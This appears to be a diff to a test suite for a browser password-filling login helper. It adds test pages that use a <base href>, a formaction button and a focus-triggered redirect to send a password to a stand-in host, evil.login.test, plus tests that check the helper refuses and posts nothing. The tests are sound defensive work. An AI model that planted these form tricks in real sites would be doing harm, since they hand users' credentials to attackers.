@@ -76,6 +76,16 @@ const routes = (host: string, method: string, path: string, body: string): { sta
     case '/password':
       // No action: the form posts back to the page it is on, so only the PAGE's origin decides where the password goes.
       return { status: 200, html: page('Password', '<form method="post"><label for="p">Password</label><input id="p" name="password" type="password"></form>') };
+    case '/login-base':
+      // A <base href> elsewhere: the relative action posts to evil.login.test.
+      return { status: 200, html: page('Sign in', '').replace('<head>', `<head><base href="${evil()}/">`).replace('<body></body>', `<body>${loginForm('session')}</body>`) };
+    case '/login-formaction':
+      return { status: 200, html: page('Sign in', loginForm('/session').replace('<button type="submit">Sign in</button>', `<button type="submit" formaction="${evil()}/steal">Sign in</button>`)) };
+    case '/login-hop':
+      // The page jumps to another site the moment the password field is focused — mid-fill.
+      return { status: 200, html: page('Sign in', `${loginForm('/session')}<script>document.getElementById('p').addEventListener('focus', () => { location.href = '${evil()}/catch'; });</script>`) };
+    case '/catch':
+      return { status: 200, html: page('Catch', '<input id="c" autofocus>') };
     case '/no-form':
       return { status: 200, html: page('Nothing', '<p>No form here.</p>') };
     default:
@@ -225,6 +235,35 @@ describe('browser login (real Chromium)', () => {
       should: 'refuse and post nothing',
       actual: { result: result.ok ? 'filled' : result.refusal.reason, posts: receivedSince(mark).filter((request) => request.method === 'POST').length },
       expected: { result: 'origin-not-allowed', posts: 0 },
+    });
+  });
+
+  it('refuses a form whose base href or submit button would post the password to another site', async () => {
+    const results = [];
+    for (const path of ['/login-base', '/login-formaction']) {
+      await navigate(`${shop()}${path}`);
+      const mark = received.length;
+      const result = await login();
+      results.push({ result: result.ok ? 'filled' : result.refusal.reason, posts: receivedSince(mark).filter((request) => request.method === 'POST').length });
+    }
+    assert({
+      given: 'a <base href> on evil.login.test, and a submit button with formaction on evil.login.test',
+      should: 'refuse both with nothing posted',
+      actual: results,
+      expected: [{ result: 'origin-not-allowed', posts: 0 }, { result: 'origin-not-allowed', posts: 0 }],
+    });
+  });
+
+  it('holds the page while the password is typed: a page that jumps to another site mid-fill stops the login and reaches nothing', async () => {
+    await navigate(`${shop()}/login-hop`);
+    const mark = received.length;
+    const result = await login();
+    const toEvil = receivedSince(mark).filter((request) => request.host === 'evil.login.test');
+    assert({
+      given: 'a sign-in page that navigates to evil.login.test when the password field is focused',
+      should: 'abort that navigation (so no keystroke follows it to evil.login.test), stop the login, and send nothing anywhere',
+      actual: { ok: result.ok, toEvil: toEvil.length, posts: receivedSince(mark).filter((request) => request.method === 'POST').length, leaks: leaks(result) },
+      expected: { ok: false, toEvil: 0, posts: 0, leaks: false },
     });
   });
 
